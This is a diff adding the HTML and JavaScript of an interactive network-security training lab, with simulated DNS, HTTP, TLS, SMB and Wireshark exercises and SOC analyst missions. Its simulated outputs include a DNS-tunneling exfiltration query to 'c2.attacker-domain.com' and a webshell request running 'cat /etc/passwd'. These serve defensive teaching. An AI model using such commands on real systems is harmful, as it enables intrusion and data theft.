+    <div class="phase-body">
+      <p class="muted" style="font-size:12px;">DNS is not just port 53. It is a hierarchical record query system (A, AAAA, TXT, MX, CNAME, PTR, NS) prone to tunneling and amplification.</p>
+      <div class="metric-box" style="margin-bottom:10px;">
+        <small>DNS QUERY SIMULATOR</small>
+        <input id="p09DnsQuery" value="login.finbank.training" style="width:100%;background:transparent;border:0;font:inherit;color:inherit;">
+      </div>
+      <div style="display:flex;gap:6px;margin-bottom:10px;">
+        <button class="btn-primary" onclick="P09.resolveDns()">Resolve Standard A Record</button>
+        <button onclick="P09.testTunnel()">Inject DNS Tunneling Payload</button>
+      </div>
+      <div id="p09DnsLog" class="terminal" style="min-height:90px;">
+        <div class="term-body" id="p09DnsBody">Ready to query DNS resolver.</div>
+      </div>
+    </div>
+  </section>
+</div>
+
+<!-- PHASE 10 & 11: HTTP & TLS -->
+<div class="grid-2">
+  <section class="phase-card" id="p10">
+    <div class="phase-head">
+      <div class="phase-title"><span class="phase-badge">PHASE 10</span> HTTP Protocol Dissection &amp; Web Threats</div>
+    </div>
+    <div class="phase-body">
+      <p class="muted" style="font-size:12px;">Dissect HTTP requests, status codes (200, 302, 401, 403, 500), headers, cookies, and cleartext credential exposures:</p>
+      <div style="display:flex;gap:6px;margin-bottom:10px;">
+        <button class="btn-primary" onclick="P10.showReq('login')">GET /login</button>
+        <button onclick="P10.showReq('webshell')">POST /cmd.php (Webshell)</button>
+        <button onclick="P10.showReq('exfil')">POST /api/exfil (Cleartext)</button>
+      </div>
+      <div class="terminal">
+        <div class="term-bar"><span id="p10HttpBar">HTTP REQUEST / RESPONSE</span><span>PORT 80</span></div>
+        <div class="term-body" id="p10HttpBody" style="max-height:160px;">Select a request above to dissect the plain text application stream.</div>
+      </div>
+    </div>
+  </section>
+
+  <section class="phase-card" id="p11">
+    <div class="phase-head">
+      <div class="phase-title"><span class="phase-badge">PHASE 11</span> TLS / HTTPS Cryptographic Flow &amp; Metadata</div>
+    </div>
+    <div class="phase-body">
+      <p class="muted" style="font-size:12px;"><strong>Encryption does not make traffic invisible.</strong> Even in TLS 1.3, network analysts inspect ClientHello, SNI (Server Name Indication), cipher suites, certs, packet sizes, and flow timing.</p>
+      <button class="btn-primary" onclick="P11.runTlsHandshake()">Simulate TLS 1.3 Handshake</button>
+      <div class="terminal" style="margin-top:10px;">
+        <div class="term-bar"><span>TLS 1.3 HANDSHAKE DISSECTOR</span><span>PORT 443</span></div>
+        <div class="term-body" id="p11TlsBody" style="max-height:160px;">Click simulate to observe what Wireshark captures during a TLS session setup.</div>
+      </div>
+    </div>
+  </section>
+</div>
+
+<!-- PHASE 12, 13, 14: DHCP, ICMP, SMB -->
+<div class="grid-3">
+  <section class="phase-card" id="p12">
+    <div class="phase-head"><div class="phase-title"><span class="phase-badge">PHASE 12</span> DHCP DORA</div></div>
+    <div class="phase-body">
+      <p class="muted" style="font-size:11.5px;"><strong>Discover → Offer → Request → Ack (UDP 67/68).</strong> Rogue DHCP servers can inject malicious default gateways to execute Man-In-The-Middle attacks.</p>
+      <button onclick="P12.runDora()">Run DORA Handshake</button>
+      <div id="p12Out" style="margin-top:8px;font-family:'JetBrains Mono',monospace;font-size:10.5px;color:var(--cyan);"></div>
+    </div>
+  </section>
+
+  <section class="phase-card" id="p13">
+    <div class="phase-head"><div class="phase-title"><span class="phase-badge">PHASE 13</span> ICMP &amp; Tunneling</div></div>
+    <div class="phase-body">
+      <p class="muted" style="font-size:11.5px;"><strong>Type 8 (Echo Request), Type 0 (Echo Reply), Type 3 (Unreachable), Type 11 (TTL Exceeded).</strong> Attackers leverage ICMP data payloads for stealth exfiltration.</p>
+      <button onclick="P13.testIcmp()">Send Ping &amp; Inspect Payload</button>
+      <div id="p13Out" style="margin-top:8px;font-family:'JetBrains Mono',monospace;font-size:10.5px;color:var(--text);"></div>
+    </div>
+  </section>
+
+  <section class="phase-card" id="p14">
+    <div class="phase-head"><div class="phase-title"><span class="phase-badge">PHASE 14</span> SMB / RPC Lateral Movement</div></div>
+    <div class="phase-body">
+      <p class="muted" style="font-size:11.5px;"><strong>TCP 445: Session Setup → Tree Connect → Admin$ / C$.</strong> Correlating unexpected internal SMB connections is the primary indicator of ransomware spreading.</p>
+      <button class="btn-primary" onclick="P14.simulateSmb()">Simulate Admin$ Tree Connect</button>
+      <div id="p14Out" style="margin-top:8px;font-family:'JetBrains Mono',monospace;font-size:10.5px;color:var(--accent);"></div>
+    </div>
+  </section>
+</div>
+
+<!-- PHASE 15 & 16: WIRESHARK INTERFACE & CONVERSATIONS -->
+<section class="phase-card" id="p16">
+  <div class="phase-head">
+    <div class="phase-title"><span class="phase-badge">PHASE 16 – 18</span> Interactive Wireshark Workspace &amp; Protocol Dissection</div>
+    <span class="badge-role badge-soc">Core Analyst Tool</span>
+  </div>
+  <div class="phase-body">
+    <p class="muted">Experience the real 3-pane Wireshark workflow: <strong>Packet List</strong>, <strong>Packet Details Tree</strong>, and <strong>Raw Packet Hex/ASCII Bytes</strong> with live display filter evaluation.</p>
+    
+    <div class="wireshark-pane" style="margin-top:12px;">
+      <!-- Display Filter Bar -->
+      <div class="ws-bar">
+        <span style="font-weight:bold;color:var(--muted)">Display Filter:</span>
+        <input id="wsFilterInput" class="ws-filter-input" placeholder="e.g. tcp.port == 443, dns, http, tcp.flags.syn == 1 && tcp.flags.ack == 0" value="">
+        <button class="btn-primary" onclick="WS.applyFilter()" style="padding:4px 10px;font-size:11px;">Apply</button>
+        <button onclick="WS.clearFilter()" style="padding:4px 10px;font-size:11px;">Clear</button>
+      </div>
+
+      <!-- Packet List Table -->
+      <div class="ws-table-wrap">
+        <table class="ws-table" id="wsPacketTable">
+          <thead>
+            <tr>
+              <th>No.</th>
+              <th>Time</th>
+              <th>Source</th>
+              <th>Destination</th>
+              <th>Protocol</th>
+              <th>Length</th>
+              <th>Info</th>
+            </tr>
+          </thead>
+          <tbody id="wsTableBody"></tbody>
+        </table>
+      </div>
+
+      <!-- Packet Details Tree -->
+      <div class="packet-tree" id="wsPacketTree">
+        <div style="color:var(--muted);font-size:11px;">Select a packet in the table above to dissect its Layer 2, Layer 3, Layer 4 and Application headers.</div>
+      </div>
+
+      <!-- Packet Bytes Hex Viewer -->
+      <div style="background:var(--code-bg);padding:8px 12px;border-top:1px solid var(--border);font-size:10.5px;color:#7ce2b0;" id="wsPacketBytes">
+        0000  00 0c 29 84 11 ae 00 50 56 c0 00 08 08 00 45 00  ..)p...PV...E.
+        0010  00 3c 41 f2 40 00 40 06 83 e1 0a 0a 14 0f 0a 0a  .<A.@.@.........
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- PHASE 19 & 20: FOLLOW TCP STREAM & TROUBLESHOOTING -->
+<div class="grid-2">
+  <section class="phase-card" id="p19">
+    <div class="phase-head">
+      <div class="phase-title"><span class="phase-badge">PHASE 19</span> Follow TCP Stream (Application Reconstruction)</div>
+    </div>
+    <div class="phase-body">
+      <p class="muted" style="font-size:12px;">A packet is isolated; <strong>Follow TCP Stream</strong> reassembles the full bidirectional conversation payload as the client and server saw it.</p>
+      <button class="btn-primary" onclick="P19.followStream()">Reconstruct Stream 0 (Cleartext Login)</button>
+      <div class="terminal" style="margin-top:10px;">
+        <div class="term-bar"><span>TCP STREAM RECONSTRUCTION #0</span><span>ASCII / UTF-8</span></div>
+        <div class="term-body" id="p19StreamBody" style="max-height:160px;color:#fda29b;">
+Click button above to follow TCP stream. Client requests will display in red; server responses in blue.
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <section class="phase-card" id="p20">
+    <div class="phase-head">
+      <div class="phase-title"><span class="phase-badge">PHASE 20</span> TCP Troubleshooting &amp; Capture Diagnostics</div>
+    </div>
+    <div class="phase-body">
+      <p class="muted" style="font-size:12px;">Distinguish between normal connection state, packet loss, duplicate ACKs, out-of-order delivery, and RST resets:</p>
+      <div style="display:flex;gap:6px;margin-bottom:10px;">
+        <button onclick="P20.loadCase('loss')">Packet Loss &amp; Retransmission</button>
+        <button onclick="P20.loadCase('dupack')">Fast Retransmit (Dup ACK)</button>
+        <button onclick="P20.loadCase('rst')">Connection Reset (Port Closed)</button>
+      </div>
+      <div id="p20DiagOut" class="metric-box" style="font-size:11px;min-height:90px;">
+        Select a capture scenario to diagnose network performance and failure modes.
+      </div>
+    </div>
+  </section>
+</div>
+
+<!-- PHASE 21, 22, 23: STATISTICS, EXPERT INFO, ABUSE -->
+<section class="phase-card" id="p21">
+  <div class="phase-head">
+    <div class="phase-title"><span class="phase-badge">PHASE 21 – 23</span> Wireshark Statistics, Expert Info &amp; Anomaly Detection</div>
+  </div>
+  <div class="phase-body">
+    <div class="grid-3">
+      <div class="subcard">
+        <h4>1. Protocol Hierarchy</h4>
+        <div style="font-family:'JetBrains Mono',monospace;font-size:11px;line-height:1.7;">
+          ▾ Frame (100% / 1,482 pkts)<br>
+          &nbsp;&nbsp;▾ Ethernet II (100%)<br>
+          &nbsp;&nbsp;&nbsp;&nbsp;▾ IPv4 (94.2% / 1,396 pkts)<br>
+          &nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;├── TCP (82.1% / 1,217 pkts)<br>
+          &nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;│&nbsp;&nbsp;&nbsp;├── TLS (68.4%)<br>
+          &nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;│&nbsp;&nbsp;&nbsp;└── HTTP (13.7%)<br>
+          &nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;└── UDP (12.1% / 179 pkts)<br>
+          &nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;└── DNS (12.1%)
+        </div>
+      </div>
+      <div class="subcard">
+        <h4>2. Expert Information Flags</h4>
+        <div style="font-size:11px;line-height:1.6;">
+          <span style="color:var(--accent);font-weight:bold;">[ERROR]</span> Connection Reset by Peer (RST)<br>
+          <span style="color:var(--amber);font-weight:bold;">[WARN]</span> TCP Spurious Retransmission<br>
+          <span style="color:var(--amber);font-weight:bold;">[WARN]</span> Suspected Duplicate ACK (x3)<br>
+          <span style="color:var(--cyan);font-weight:bold;">[NOTE]</span> TLS Handshake SNI: login.finbank.training<br>
+          <span style="color:var(--green);font-weight:bold;">[CHAT]</span> HTTP 200 OK Response
+        </div>
+      </div>
+      <div class="subcard">
+        <h4>3. Protocol Abuse Detector</h4>
+        <p class="muted" style="font-size:11px;">Identifies high-entropy DNS queries, C2 periodic beacons, and bulk SMB exfiltration:</p>
+        <button class="btn-primary" onclick="P23.detectAnomalies()">Scan PCAP for Anomalies</button>
+        <div id="p23AnomalyResult" style="margin-top:8px;font-size:11px;color:var(--accent);"></div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- PHASE 24 – 28: ROLE-ALIGNED ENTERPRISE CONSOLES -->
+<section class="phase-card" id="p24">
+  <div class="phase-head">
+    <div class="phase-title"><span class="phase-badge">PHASE 24 – 28</span> Multi-Role Enterprise Cybersecurity Consoles</div>
+    <span class="badge-role badge-soc">SLA &amp; Operations Aligned</span>
+  </div>
+  <div class="phase-body">
+    <p class="muted">Every packet decision drives real security outcomes. Select a cybersecurity role below to execute specialized workflows:</p>
+    
+    <div class="role-tabs">
+      <button class="role-tab active" onclick="switchRole('soc')">01 SOC Analyst (L1/L2)</button>
+      <button class="role-tab" onclick="switchRole('vapt')">02 VAPT / Pentester</button>
+      <button class="role-tab" onclick="switchRole('firewall')">03 Firewall Engineer</button>
+      <button class="role-tab" onclick="switchRole('threat')">04 Threat Hunter</button>
+      <button class="role-tab" onclick="switchRole('grc')">05 GRC &amp; Compliance</button>
+    </div>
+
+    <!-- SOC Panel -->
+    <div class="role-panel active" id="panel-soc">
+      <div class="grid-2">
+        <div class="subcard">
+          <h4>SIEM Alert Log &amp; Triage (SLA: 15 Minutes)</h4>
+          <div class="metric-box" style="margin-bottom:8px;"><small>ALERT ID</small><b>ALERT-9824: Suspicious Inbound Connection on Port 4444</b></div>
+          <p class="muted" style="font-size:11.5px;">Host 10.10.20.15 accepted inbound TCP connection on non-standard port 4444 from external IP 185.44.21.8 followed by interactive shell traffic.</p>
+          <div style="display:flex;gap:8px;">
+            <button class="btn-primary" onclick="RoleOps.socContain('isolate')">Isolate Host (10.10.20.15)</button>
+            <button onclick="RoleOps.socContain('kill')">Kill Process PID 4812</button>
+            <button onclick="RoleOps.socContain('fp')">Mark False Positive</button>
+          </div>
+        </div>
+        <div class="subcard">
+          <h4>Triage Log</h4>
+          <div class="terminal"><div class="term-body" id="socTriageLog">Awaiting SOC Analyst action...</div></div>
+        </div>
+      </div>
+    </div>
+
+    <!-- VAPT Panel -->
+    <div class="role-panel" id="panel-vapt">
+      <div class="grid-2">
+        <div class="subcard">
+          <h4>Nmap Port Scanner &amp; Banner Grabbing</h4>
+          <div style="display:flex;gap:6px;margin-bottom:10px;">
+            <input id="vaptCmdInput" value="nmap -sV -sC -p 21,22,80,443,445,8080 10.10.20.15" style="flex:1;background:var(--bg-input);border:1px solid var(--border);border-radius:4px;padding:6px;font-family:'JetBrains Mono',monospace;font-size:11px;">
+            <button class="btn-primary" onclick="RoleOps.runNmap()">Scan Target</button>
+          </div>
+          <div class="terminal"><div class="term-body" id="vaptScanOut">Execute scan to identify open ports, service versions, and CVE vulnerabilities.</div></div>
+        </div>
+        <div class="subcard">
+          <h4>Vulnerability &amp; CVE Mapping</h4>
+          <div id="vaptVulnOut" class="metric-box" style="min-height:120px;font-size:11.5px;">
+            No scan executed yet. Run nmap scan on target.
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <!-- Firewall Panel -->
+    <div class="role-panel" id="panel-firewall">
+      <div class="grid-2">
+        <div class="subcard">
+          <h4>Stateful ACL Rule Generator</h4>
+          <div class="grid-2" style="gap:6px;margin-bottom:8px;">
+            <div class="metric-box"><small>SOURCE ZONE</small><select id="fwSrcZone" style="width:100%;background:transparent;border:0;"><option>Internal LAN (10.10.20.0/24)</option><option>DMZ (172.16.10.0/24)</option><option>External (Any)</option></select></div>
+            <div class="metric-box"><small>DESTINATION PORT</small><input id="fwDstPort" value="445" style="width:100%;background:transparent;border:0;"></div>
+          </div>
+          <div class="metric-box" style="margin-bottom:8px;"><small>ACTION</small><select id="fwAction" style="width:100%;background:transparent;border:0;"><option value="DENY">DENY (Block Lateral Movement)</option><option value="ALLOW">ALLOW</option></select></div>
+          <button class="btn-cyan" onclick="RoleOps.applyFwRule()">Deploy Firewall Rule</button>
+        </div>
+        <div class="subcard">
+          <h4>Active Firewall Rulebase</h4>
+          <div class="terminal"><div class="term-body" id="fwRuleLog">Rule 1: ALLOW TCP 80,443 INGRESS TO DMZ<br>Rule 2: DENY ANY ANY (Default Egress)</div></div>
+        </div>
+      </div>
+    </div>
+
+    <!-- Threat Hunter Panel -->
+    <div class="role-panel" id="panel-threat">
+      <div class="grid-2">
+        <div class="subcard">
+          <h4>MITRE ATT&amp;CK Mapping &amp; Sigma Rule Generator</h4>
+          <div style="font-size:11.5px;color:var(--muted);line-height:1.6;margin-bottom:10px;">
+            • <strong>T1071.001:</strong> Web Protocols C2 (HTTP/S)<br>
+            • <strong>T1071.004:</strong> DNS Exfiltration (High query volume)<br>
+            • <strong>T1571:</strong> Non-Standard Port Communication (TCP/8443, 4444)<br>
+            • <strong>T1046:</strong> Network Service Discovery (SYN Sweeps)
+          </div>
+          <button class="btn-primary" onclick="RoleOps.generateSigma()">Generate Sigma / Suricata Rule</button>
+        </div>
+        <div class="subcard">
+          <h4>Sigma Detection Rule</h4>
+          <div class="terminal"><div class="term-body" id="sigmaRuleOut">Click generate to build Sigma detection logic for non-standard port beaconing.</div></div>
+        </div>
+      </div>
+    </div>
+
+    <!-- GRC Panel -->
+    <div class="role-panel" id="panel-grc">
+      <div class="grid-2">
+        <div class="subcard">
+          <h4>Regulatory &amp; Framework Compliance Auditor</h4>
+          <div style="font-size:11.5px;color:var(--muted);line-height:1.6;">
+            • <strong>PCI-DSS 4.0 Req 1.2:</strong> Prohibit insecure cleartext protocols (Telnet 23, FTP 21, HTTP 80) in Cardholder Data Environments.<br>
+            • <strong>NIST SP 800-53 CM-7:</strong> Least Functionality — Disable all unapproved ports, protocols, and services.<br>
+            • <strong>ISO/IEC 27001:2022 A.8.20:</strong> Network Security controls.
+          </div>
+          <button style="margin-top:10px;" onclick="RoleOps.runAudit()">Audit Network Configuration</button>
+        </div>
+        <div class="subcard">
+          <h4>Compliance Gap Report</h4>
+          <div id="grcAuditOut" class="metric-box" style="min-height:100px;font-size:11.5px;">Click Audit to check environment against PCI-DSS and NIST standards.</div>
+        </div>
+      </div>
+    </div>
+
+  </div>
+</section>
+
+<!-- PHASE 29: CYBER PRESSURE SLA MISSIONS -->
+<section class="phase-card" id="p29">
+  <div class="phase-head">
+    <div class="phase-title"><span class="phase-badge">PHASE 29</span> Cyber Pressure SLA Mission Arena</div>
+    <span class="sla-timer" id="pressureTimer">⏳ SLA: 60s</span>
+  </div>
+  <div class="phase-body">
+    <p class="muted">RangeForce-style timed incident response. Analyze the active packet stream, identify the attacking port/protocol, and enforce containment before SLA expiration.</p>
+    <div class="subcard">
+      <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:10px;">
+        <h4 id="missionTitle" style="margin:0;color:var(--accent);">MISSION 01: Critical Ransomware SMB Propagation</h4>
+        <button class="btn-primary" onclick="Missions.start()">Start Mission (Timer: 60s)</button>
+      </div>
+      <p id="missionDesc" class="muted" style="font-size:12px;">Host 10.10.20.15 is scanning the entire 10.10.20.0/24 subnet on TCP 445 (SMB) with high packet velocity. What is the immediate containment action?</p>
+      <div id="missionOpts" style="display:flex;flex-direction:column;gap:6px;margin-top:10px;"></div>
+      <div id="missionFeedback" style="margin-top:10px;font-size:12px;font-weight:bold;"></div>
+    </div>
+  </div>
+</section>
+
+<!-- PHASE 30: FINAL CAPSTONE INCIDENT -->
+<section class="phase-card" id="p30">
+  <div class="phase-head">
+    <div class="phase-title"><span class="phase-badge">PHASE 30</span> Final Certification Capstone: Comprehensive PCAP Investigation</div>
+    <span class="badge-role badge-soc">10-Point Master Triage</span>
+  </div>
+  <div class="phase-body">
+    <p class="muted">Analyze the entire capture file <code style="color:var(--cyan)">enterprise_breach.pcap</code> and produce the root-cause incident report answering all 10 core triage questions:</p>
+    <div class="grid-2">
+      <div class="subcard">
+        <h4>10-Point Investigation Matrix</h4>
+        <div style="display:flex;flex-direction:column;gap:6px;" id="capstoneQuestions"></div>
+        <button class="btn-primary" style="margin-top:12px;" onclick="Capstone.submitReport()">Submit Final Incident Report</button>
+      </div>
+      <div class="subcard">
+        <h4>Incident Forensic Verdict &amp; Scorecard</h4>
+        <div id="capstoneVerdict" class="metric-box" style="min-height:220px;font-size:11.5px;">
+          Complete all 10 triage questions to evaluate your forensic investigation report.
+        </div>
+      </div>
+    </div>
+  </div>
+</section>
+
+</main>
+
+<script>
+/* Theme Toggle */
+function toggleTheme() {
+  var cur = document.documentElement.getAttribute('data-theme') === 'dark' ? 'light' : 'dark';
+  document.documentElement.setAttribute('data-theme', cur);
+  try { localStorage.setItem('shadowxlab-theme', cur); } catch (e) {}
+  var btn = document.getElementById('themeToggle');
+  if (btn) btn.textContent = cur === 'dark' ? '🌙' : '☀️';
+}
+(function(){
+  var btn = document.getElementById('themeToggle');
+  if(btn){
+    var cur = document.documentElement.getAttribute('data-theme');
+    btn.textContent = cur==='dark'?'🌙':'☀️';
+  }
+})();
+
+/* Phase 01 */
+const P01 = {
+  createSocket: function() {
+    const val = document.getElementById('p01AppSelect').value;
+    const out = document.getElementById('p01SocketOutput');
+    if (val === 'https') {
+      out.innerHTML = '<span style="color:#34d399">✓ SOCKET_CREATED</span><br>Local: 192.168.1.10:51542 (Ephemeral, Bound by OS)<br>Remote: 93.184.216.34:443 (TCP Web Server)<br>Kernel Buffer: 64KB Rx / 64KB Tx | State: SYN_SENT';
+    } else if (val === 'ssh') {
+      out.innerHTML = '<span style="color:#34d399">✓ SOCKET_CREATED</span><br>Local: 192.168.1.10:52110 (Ephemeral)<br>Remote: 10.10.20.5:22 (TCP SSH Daemon)<br>Kernel Descriptor: fd=4 | Protocol: IPPROTO_TCP (6)';
+    } else {
+      out.innerHTML = '<span style="color:#34d399">✓ SOCKET_CREATED</span><br>Local: 192.168.1.10:58920 (Ephemeral)<br>Remote: 8.8.8.8:53 (UDP DNS Resolver)<br>Type: SOCK_DGRAM (Stateless) | Protocol: IPPROTO_UDP (17)';
+    }
+  }
+};
+
+/* Phase 02 */
+const P02 = {
+  update: function() {
+    const srcIp = document.getElementById('p02SrcIp').value;
+    const srcPort = document.getElementById('p02SrcPort').value;
+    const dstIp = document.getElementById('p02DstIp').value;
+    const dstPort = document.getElementById('p02DstPort').value;
+    const proto = document.getElementById('p02Proto').value;
+    document.getElementById('p02TupleSummary').textContent = `5-Tuple: ${srcIp}:${srcPort} ──[${proto}]──► ${dstIp}:${dstPort}`;
+  },
+  reverseFlow: function() {
+    const srcIp = document.getElementById('p02SrcIp').value;
+    const srcPort = document.getElementById('p02SrcPort').value;
+    const dstIp = document.getElementById('p02DstIp').value;
+    const dstPort = document.getElementById('p02DstPort').value;
+    document.getElementById('p02SrcIp').value = dstIp;
+    document.getElementById('p02SrcPort').value = dstPort;
+    document.getElementById('p02DstIp').value = srcIp;
+    document.getElementById('p02DstPort').value = srcPort;
+    document.getElementById('p02Dir').textContent = 'INBOUND (REPLY)';
+    P02.update();
+  }
+};
+
+/* Phase 03 */
+const PORT_DB = {
+  '21': 'FTP (File Transfer Protocol) - Cleartext authentication',
+  '22': 'SSH (Secure Shell) / SFTP - Encrypted remote management',
+  '23': 'Telnet - Insecure cleartext terminal (Prohibited by PCI-DSS)',
+  '25': 'SMTP - Mail routing (Cleartext default; port 587/465 for TLS)',
+  '53': 'DNS - Domain Name System (UDP standard / TCP zone transfer & >512B)',
+  '67': 'DHCP Server (UDP 67) / Client (UDP 68)',
+  '80': 'HTTP - Cleartext web traffic',
+  '88': 'Kerberos - Active Directory authentication ticket granting',
+  '110': 'POP3 - Post Office Protocol (Port 995 for POP3S)',
+  '123': 'NTP - Network Time Protocol (UDP time synchronization)',
+  '135': 'MSRPC - Microsoft RPC Endpoint Mapper',
+  '143': 'IMAP - Internet Message Access Protocol (Port 993 for IMAPS)',
+  '389': 'LDAP - Lightweight Directory Access Protocol (Port 636 for LDAPS)',
+  '443': 'HTTPS / TLS / QUIC (HTTP/3) / VPN tunneling transport',
+  '445': 'SMB - Server Message Block (File sharing & lateral movement)',
+  '3306': 'MySQL Database listener',
+  '3389': 'RDP - Microsoft Remote Desktop Protocol',
+  '4444': 'Metasploit Default Reverse Shell Listener (High Security Risk)',
+  '8080': 'Alternative HTTP Proxy / Tomcat / Node web services',
+  '8443': 'Alternative HTTPS / C2 Beaconing Channel'
+};
+const P03 = {
+  searchPort: function() {
+    const q = document.getElementById('p03PortSearch').value.trim();
+    const res = document.getElementById('p03PortResult');
+    if (!q) { res.textContent = ''; return; }
+    if (PORT_DB[q]) {
+      res.innerHTML = `<strong style="color:var(--cyan)">Port ${q}:</strong> ${PORT_DB[q]}`;
+    } else {
+      res.innerHTML = `<strong style="color:var(--amber)">Port ${q}:</strong> Unassigned / Custom Application Service`;
+    }
+  }
+};
+
+/* Phase 04: TCP Handshake */
+let handshakeStep = 0;
+const P04 = {
+  stepHandshake: function() {
+    const pkt = document.getElementById('p04Packet');
+    const log = document.getElementById('p04LogBody');
+    const state = document.getElementById('p04StateLabel');
+    if (handshakeStep === 0) {
+      pkt.style.display = 'block';
+      pkt.textContent = '1. SYN [Seq=0]';
+      pkt.style.left = '20%';
+      setTimeout(() => { pkt.style.left = '70%'; }, 50);
+      state.textContent = 'SYN_SENT';
+      log.textContent = '1. Client sends SYN (Seq=1000, Win=65535, MSS=1460, SACK_PERM=1)';
+      handshakeStep = 1;
+    } else if (handshakeStep === 1) {
+      pkt.textContent = '2. SYN-ACK [Seq=0, Ack=1]';
+      pkt.style.left = '70%';
+      setTimeout(() => { pkt.style.left = '20%'; }, 50);
+      state.textContent = 'SYN_RECEIVED';
+      log.textContent += '\n2. Server replies with SYN-ACK (Seq=5000, Ack=1001, Win=65535)';
+      handshakeStep = 2;
+    } else if (handshakeStep === 2) {
+      pkt.textContent = '3. ACK [Seq=1, Ack=1]';
+      pkt.style.left = '20%';
+      setTimeout(() => { pkt.style.left = '70%'; }, 50);
+      state.textContent = 'ESTABLISHED';
+      log.textContent += '\n3. Client sends ACK (Seq=1001, Ack=5001). CONNECTION FULLY ESTABLISHED!';
+      handshakeStep = 3;
+    }
+  },
+  sendRst: function() {
+    const pkt = document.getElementById('p04Packet');
+    pkt.style.display = 'block';
+    pkt.textContent = 'RST [Connection Aborted]';
+    pkt.style.background = '#dc2626';
+    document.getElementById('p04StateLabel').textContent = 'CLOSED (RST)';
+    document.getElementById('p04LogBody').textContent += '\n[!] RST received. Operating system forcefully tore down socket buffer.';
+  },
+  resetHandshake: function() {
+    handshakeStep = 0;
+    const pkt = document.getElementById('p04Packet');
+    pkt.style.display = 'none';
+    pkt.style.background = '#ff3b30';
+    document.getElementById('p04StateLabel').textContent = 'CLOSED';
+    document.getElementById('p04LogBody').textContent = 'Ready to initiate TCP 3-Way Handshake.';
+  }
+};
+
+/* Phase 05: Encapsulation */
+const P05 = {
+  runPipeline: function() {
+    const el = document.getElementById('p05PipelineBody');
+    el.innerHTML = `1. [Application] Generates HTTP GET / HTTP/1.1 (Payload Length: 24 bytes)
+2. [Transport Layer] Prepends TCP Header (Src Port 51542, Dst Port 80, Seq 1, Ack 1, Flags: PSH/ACK)
+3. [Network Layer] Prepends IPv4 Header (Src: 10.10.20.15, Dst: 10.10.20.10, TTL: 64, Protocol: 6)
+4. [Data Link Layer] Prepends Ethernet Header (Dst MAC: 00:50:56:c0:00:08, EtherType: 0x0800) + Appends FCS CRC32
+5. [Physical Layer] Network Interface Card modulates 66-byte frame into Manchester electrical pulses on wire!
+-- DECAPSULATION ON SERVER --
+6. [Server NIC] Validates FCS CRC32 checksum -> Strips Ethernet Header -> Passes IPv4 packet to Kernel
+7. [Server Kernel] Inspects Dst IP -> Validates IP Checksum -> Strips IPv4 Header -> Passes TCP segment
+8. [Server TCP Stack] Matches (10.10.20.15:51542 -> 10.10.20.10:80) to listening socket fd=3 -> Strips TCP Header
+9. [Web Server App] Apache/Nginx reads plain HTTP request string from socket buffer!`;
+  }
+};
+
+/* Phase 06 & 07 */
+const P06 = {
+  inspectFrame: function() {
+    document.getElementById('p06FrameOut').innerHTML = '<span style="color:#34d399">Ethernet Frame:</span> Dest MAC=00:50:56:c0:00:08 | Src MAC=00:50:56:ea:32:01 | EtherType=0x0800 (IPv4) | Total Frame=66 bytes | FCS=Valid';
+  }
+};
+const P07 = {
+  toggleFrag: function() {
+    document.getElementById('p07FragOut').innerHTML = '<span style="color:#f59e0b">Fragmentation Triggered:</span> MTU 1500 exceeded (Payload: 2800B) -> Split into Fragment 1 (Offset 0, MF=1) and Fragment 2 (Offset 1480, MF=0). Identification=0x41f2 preserved.';
+  }
+};
+
+/* Phase 08 & 09 */
+const P08 = {
+  sendArpRequest: function() {
+    document.getElementById('p08ArpAlert').innerHTML = '<span style="color:#34d399">ARP Broadcast:</span> "Who has 10.10.20.10? Tell 10.10.20.15" -> Unicast reply from 00:50:56:c0:00:08.';
+  },
+  simulateSpoof: function() {
+    document.getElementById('p08ArpTable').innerHTML = `Internet Address    Physical Address      Type
+10.10.20.1          AA:BB:CC:99:99:99     dynamic (SPOOFED!)
+10.10.20.10         AA:BB:CC:99:99:99     dynamic (SPOOFED!)`;
+    document.getElementById('p08ArpAlert').innerHTML = '<span style="color:var(--accent);font-weight:bold;">[ALERT] Duplicate MAC detected for Gateway and Server! Active ARP Poisoning MITM in progress.</span>';
+  }
+};
+
+const P09 = {
+  resolveDns: function() {
+    const q = document.getElementById('p09DnsQuery').value;
+    document.getElementById('p09DnsBody').innerHTML = `Standard Query A ${q} (Transaction ID: 0x48a1)
+Flags: 0x0100 (Standard recursive query)
+Authoritative Answer: ${q} -> 10.10.20.10 (TTL: 300s)`;
+  },
+  testTunnel: function() {
+    document.getElementById('p09DnsBody').innerHTML = `<span style="color:#ff3b30">[ALERT] DNS TUNNELING DETECTED:</span>
+Query: aW5maWx0cmF0aW9uX3Bhc3N3b3Jkc19rZXk.c2.attacker-domain.com
+Record Type: TXT | Entropy: 4.88 (High) | Query Length: 64B
+Indicator: Base64 payload exfiltration via recursive DNS resolver!`;
+  }
+};
+
+/* Phase 10 & 11 */
+const P10 = {
+  showReq: function(type) {
+    const bar = document.getElementById('p10HttpBar');
+    const body = document.getElementById('p10HttpBody');
+    if (type === 'login') {
+      bar.textContent = 'HTTP/1.1 POST /api/v1/auth - CLEARTEXT';
+      body.innerHTML = `POST /api/v1/auth HTTP/1.1
+Host: finbank.training
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+Content-Type: application/json
+Content-Length: 48
+
+{"username": "finance01", "password": "Password123!"}
+
+HTTP/1.1 200 OK
+Set-Cookie: session=standard_user_1001; Path=/; HttpOnly`;
+    } else if (type === 'webshell') {
+      bar.textContent = 'HTTP/1.1 POST /uploads/cmd.php - WEBSHELL EXECUTION';
+      body.innerHTML = `<span style="color:#ff3b30">POST /uploads/cmd.php HTTP/1.1
+Host: finbank.training
+User-Agent: curl/7.88.1
+
+cmd=cat+/etc/passwd
+
+HTTP/1.1 200 OK
+root:x:0:0:root:/root:/bin/bash
+www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin</span>`;
+    } else {
+      bar.textContent = 'HTTP/1.1 POST /api/exfil - DATA EXFILTRATION';
